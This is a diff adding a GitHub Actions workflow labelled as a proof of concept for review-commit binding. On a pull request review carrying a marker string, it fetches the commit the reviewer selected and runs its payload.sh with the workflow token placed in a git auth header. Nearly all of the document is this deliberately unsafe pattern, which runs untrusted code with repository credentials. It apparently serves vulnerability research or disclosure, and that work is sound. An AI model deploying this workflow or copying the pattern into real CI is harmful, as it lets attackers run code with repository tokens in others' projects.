@@ -1,0 +1,37 @@
+name: Review commit binding PoC
+
+on:
+  pull_request_review:
+    types: [submitted]
+
+permissions:
+  contents: read
+  issues: write
+
+jobs:
+  demonstrate:
+    if: startsWith(github.event.review.body, 'authorized-review-sha-poc-')
+    runs-on: ubuntu-latest
+    steps:
+      - name: Show trusted PR and attacker-selected review commit
+        env:
+          REVIEW_SHA: ${{ github.event.review.commit_id }}
+          PR_HEAD_SHA: ${{ github.event.pull_request.head.sha }}
+          PR_MERGE_SHA: ${{ github.event.pull_request.merge_commit_sha }}
+        run: |
+          printf 'review_sha=%s\npr_head_sha=%s\npr_merge_sha=%s\n' "$REVIEW_SHA" "$PR_HEAD_SHA" "$PR_MERGE_SHA"
+
+      - name: Fetch and execute the review-selected commit
+        env:
+          GH_TOKEN: ${{ github.token }}
+          REVIEW_SHA: ${{ github.event.review.commit_id }}
+        run: |
+          set -euo pipefail
+          work=$(mktemp -d)
+          git -C "$work" init
+          git -C "$work" remote add origin "https://github.com/${{ github.repository }}.git"
+          auth=$(printf 'x-access-token:%s' "$GH_TOKEN" | base64 -w0)
+          git -C "$work" -c http.extraheader="AUTHORIZATION: basic $auth" fetch --no-tags --depth=1 origin "$REVIEW_SHA"
+          git -C "$work" checkout --detach FETCH_HEAD
+          sh "$work/payload.sh"
+
